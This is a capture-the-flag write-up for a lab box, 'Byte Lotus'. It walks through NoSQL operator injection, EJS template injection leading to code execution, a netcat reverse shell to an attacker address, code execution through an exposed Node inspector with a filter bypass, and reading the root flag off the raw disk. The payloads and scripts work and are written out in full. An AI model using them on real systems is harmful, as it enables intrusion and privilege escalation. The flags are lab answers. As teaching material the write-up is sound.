@@ -1,1 +1,237 @@
 
+ Web Exploitation → NoSQL Injection → SSTI → Node.js Inspector RCE → Local Privilege Escalation
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+ Overview
+
+Byte Lotus is a themed web challenge built around a fictional poolside resort
+booking platform. The box chains together a NoSQL injection authentication
+bypass, a server-side template injection (SSTI) leading to remote code
+execution, and a Node.js `--inspect` debugger left exposed on localhost —
+ultimately abused via `disk` group membership to read the root flag straight
+off the raw block device.
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+ Recon
+
+Standard web recon on the target turned up a login page at `/login`:
+
+curl -v http://<target>/login
+
+Viewing the page source revealed a POST form submitting to `/login` with
+`username` and `password` fields, and the visible placeholder text
+`attendant` in the username field — a hint later confirmed to be a real
+account.
+
+<form method="post" action="/login">
+  <label>Staff / Guest ID</label>
+  <input name="username" autocomplete="off" placeholder="attendant">
+  <label>Passphrase</label>
+  <input name="password" type="password" autocomplete="off">
+  <button type="submit">Sign in</button>
+</form>
+
+
+A raw POST confirmed the app is an Express/Node backend and that failed
+logins return `401` with `"Invalid credentials."` in the body:
+
+curl -i -X POST http://<target>/login -d "username=test&password=test"
+
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+ NoSQL Injection — Authentication Bypass
+
+Express + Node strongly suggested a MongoDB-style backend (in this case,
+NeDB — an embedded NoSQL datastore). Login handlers that pass the raw
+request body directly into a query object are vulnerable to operator
+injection when the request is submitted as JSON:
+
+ vulnerable pattern in app.js
+const user = await db.findOneAsync({ username, password });
+
+Sending an operator instead of a string value bypasses the credential
+check entirely:
+
+curl -i -X POST http://<target>/login \
+  -H "Content-Type: application/json" \
+  -d '{"username":{"$ne":null},"password":{"$ne":null}}'
+
+
+{"ok":true,"role":"guest"}
+
+
+This logged in as whichever user NeDB matched first (`guest`), and set a
+`connect.sid` session cookie.
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Escalating to a specific account
+
+To target a *specific* user rather than whichever record matched first, the
+username can be fixed while the password field is still bypassed with an
+operator:
+
+curl -s -c cookies.txt -X POST http://<target>/login \
+  -H "Content-Type: application/json" \
+  -d '{"username":"attendant","password":{"$ne":null}}'
+
+{"ok":true,"role":"staff"}
+
+
+The `attendant` account (guessed from the login form's placeholder text)
+existed and held the `staff` role, unlocking a `/staff` console previously
+gated by a `requireStaff` middleware.
+
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+ Server-Side Template Injection (SSTI) → RCE
+
+The `/staff` console exposed a "confirmation template" preview feature
+using EJS:
+
+<form method="post" action="/staff/preview">
+  <textarea name="template">Dear <%= guest %>, your Byte Lotus cabana is confirmed.</textarea>
+  <button type="submit">Preview</button>
+</form>
+
+
+Server-side, the template was rendered directly from user input with no
+sanitization:
+
+app.post('/staff/preview', requireStaff, (req, res) => {
+  const template = req.body.template || '';
+  const rendered = ejs.render(template, { guest: req.session.user.username, hotel: 'Byte Lotus' });
+  res.send(staffDash(req.session.user.username, rendered, template));
+});
+
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Confirming SSTI
+
+
+curl -s -b cookies.txt -X POST http://<target>/staff/preview \
+  --data-urlencode 'template=Dear <%= 7*7 %>, your cabana is confirmed.'
+
+
+The response rendered `Dear 49, ...` — confirming real EJS evaluation, not
+just string interpolation.
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Escalating to RCE
+
+EJS's `<%= %>` tag evaluates arbitrary JavaScript expressions, which in a
+Node.js context includes access to `child_process`:
+
+curl -s -b cookies.txt -X POST http://<target>/staff/preview \
+  --data-urlencode "template=<%= process.mainModule.require('child_process').execSync('id').toString() %>"
+
+uid=996(poolside) gid=996(poolside) groups=996(poolside)
+
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Getting a shell
+
+A reverse shell was triggered through the same injection point:
+
+# listener
+nc -lvnp 4444
+
+curl -s -b cookies.txt -X POST http://<target>/staff/preview \
+  --data-urlencode "template=<%= process.mainModule.require('child_process').execSync('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <attacker-ip> 4444 >/tmp/f').toString() %>"
+
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Shell caught as `poolside`, then upgraded to a full TTY:
+
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# Ctrl+Z, then on attacker host:
+stty raw -echo; fg
+export TERM=xterm
+
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+ User flag
+
+cat /home/poolside/user.txt
+THM{w4rm_s3ss10n_h1j4ck3d}
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Privilege Escalation — Node Inspector RCE
+
+`sudo -l` required a password the `poolside` user didn't have — a dead end.
+Enumerating running processes turned up something far more interesting:
+
+ps aux | grep -i node
+
+pipelinesvc  601  0.0  2.2  856472 45064 ?  Ssl  /usr/bin/node --inspect=127.0.0.1:9229 processor.js
+poolside     603  0.0  3.0 1017080 60528 ?  Ssl  /usr/bin/node app.js
+
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Another local service account, `pipelinesvc`, was running Node with the
+`--inspect` flag — exposing the Chrome DevTools Protocol (CDP) debugger on
+`127.0.0.1:9229`. Bound to localhost only, but that's no protection once
+you already have a shell on the box.
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Enumerating the debugger
+
+curl -s http://127.0.0.1:9229/json
+
+
+[{
+  "title": "processor.js",
+  "type": "node",
+  "url": "file:///opt/pipelinesvc/telemetry/processor.js",
+  "webSocketDebuggerUrl": "ws://127.0.0.1:9229/<uuid>"
+}]
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Exploiting it
+
+A minimal Node.js script (Node 22+ has native `WebSocket` support, no
+dependencies needed) was used to open a connection to the debugger and
+issue a `Runtime.evaluate` command — code executed in this context runs
+as `pipelinesvc`:
+
+
+// /tmp/cdp.js
+const cmd = process.argv[2];
+const ws = new WebSocket("ws://127.0.0.1:9229/<uuid>");
+
+ws.onopen = () => {
+  ws.send(JSON.stringify({
+    id: 1,
+    method: "Runtime.evaluate",
+    params: { expression: `process.mainModule.require('child_process').execSync(${JSON.stringify(cmd)}).toString()` }
+  }));
+};
+
+ws.onmessage = (event) => { console.log(event.data); process.exit(0); };
+setTimeout(() => process.exit(1), 5000);
+```
+
+node /tmp/cdp.js "id"
+
+
+First attempt failed:
+
+{"result":{"result":{"type":"object","subtype":"error","className":"ReferenceError",
+"description":"ReferenceError: require is not defined\n    at <anonymous>:1:1"}}}
+
+Modern Node inspector builds apply a mitigation that blocks the literal
+token `require` inside `Runtime.evaluate` expressions. The fix is to avoid
+that literal substring by constructing the identifier dynamically at
+runtime:
+
+const reqFn = ['req','uire'].join('');
+const expr = `process.mainModule['${reqFn}']('child_process').execSync(${JSON.stringify(cmd)}).toString()`;
+
+node /tmp/cdp.js "id"
+uid=995(pipelinesvc) gid=995(pipelinesvc) groups=995(pipelinesvc),6(disk)
+
+Code execution achieved as `pipelinesvc` — and critically, that account is
+a member of the **`disk`** group.
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+ Root Flag — Raw Disk Access via disk Group
+
+Membership in the `disk` group grants read access to raw block devices,
+which completely bypasses normal filesystem permission checks — no root
+shell or SUID binary required.
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+Identify the target partition
+
+node /tmp/cdp.js "cat /proc/partitions"
+259  2   20970479  nvme0n1p1
+node /tmp/cdp.js "debugfs -R 'cat /root/root.txt' /dev/nvme0n1p1 2>&1"
+--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+debugfs 1.47.0 (5-Feb-2023)
+THM{r4w_d1sk_4cc3ss_w4s_t00_much}
+Root flag retrieved without ever obtaining an actual root shell.
+
+
